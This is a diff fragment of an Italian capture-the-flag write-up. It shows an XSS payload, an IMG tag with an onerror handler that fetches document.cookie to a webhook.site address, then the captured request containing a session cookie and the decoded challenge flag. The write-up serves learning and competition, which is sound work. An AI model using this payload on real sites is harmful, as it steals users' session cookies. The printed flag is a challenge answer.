@@ -22,3 +22,7 @@ Cambiandolo in :
 <IMG SRC=stocazzo onerror="fetch('https://webhook.site/9d6b3b85-c256-486f-a46d-edd0e5348ee7/'+document.cookie)"></img>
 
 Verrà triggerata una ricerca dell'immagine che fallirà e quindi all'errore verrà eseguito il JS che farà pingback ad una propria webhook con il cookie allegato, che come sappiamo il cookie è proprio la flag.
+
+https://webhook.site/9d6b3b85-c256-486f-a46d-edd0e5348ee7/PHPSESSID=segreto;%20flag=CCIT%7BJu57_b3c4Us3_1Ts_4n_H34d3R_d03Sn7_M34n_1t_c4n7_c0n741n_xSs_0f2a3ca5%7D
+
+CCIT%7BJu57_b3c4Us3_1Ts_4n_H34d3R_d03Sn7_M34n_1t_c4n7_c0n741n_xSs_0f2a3ca5%7D --> CCIT{Ju57_b3c4Us3_1Ts_4n_H34d3R_d03Sn7_M34n_1t_c4n7_c0n741n_xSs_0f2a3ca5}
